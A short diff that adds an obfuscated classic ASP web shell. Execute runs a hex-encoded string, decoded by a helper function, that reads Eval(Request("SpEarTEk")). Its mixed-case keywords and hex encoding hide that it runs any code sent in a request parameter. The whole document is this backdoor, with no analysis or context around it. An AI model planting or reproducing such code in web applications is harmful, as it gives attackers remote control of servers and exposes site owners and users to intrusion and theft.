@@ -1,0 +1,4 @@
+<%<!--"-->
+eXeCUte(CON("4576416C28524551756553542822537045617254456b222929"))
+FuNCtION CON(bYref stRhEX):DiM lEnGTh:dIm max:diM str:max = LEn(sTRHeX):FoR lEnGTH = 1 To maX Step 2:stR = StR & chR("&h" & MiD(sTrhEX, LENGTH, 2)):NExt:Con = STr:eND fUNctION')
+%>
